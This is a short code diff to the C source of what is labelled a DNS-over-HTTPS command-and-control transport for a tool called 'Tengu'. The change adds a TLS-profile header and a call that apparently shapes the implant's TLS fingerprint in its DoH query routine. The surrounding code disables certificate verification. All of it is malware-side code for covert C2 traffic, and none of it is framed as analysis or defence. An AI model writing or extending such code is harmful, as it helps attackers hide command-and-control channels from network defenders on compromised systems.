@@ -10,6 +10,7 @@
 #include <curl/curl.h>
 
 #include "tengu.h"
+#include "tls_profile.h"
 
 // DNS/DoH C2 Transport for Tengu
 //
@@ -284,6 +285,7 @@ static int doh_query(const uint8_t* qwire, int qlen, uint8_t** out) {
     curl_easy_setopt(curl, CURLOPT_TIMEOUT, (long)DNS_TIMEOUT_S * 2);
     curl_easy_setopt(curl, CURLOPT_SSL_VERIFYPEER, 0L);
     curl_easy_setopt(curl, CURLOPT_SSL_VERIFYHOST, 0L);
+    tengu_curl_apply_tls_profile(curl);
 
     CURLcode rc = curl_easy_perform(curl);
     curl_slist_free_all(hdrs);
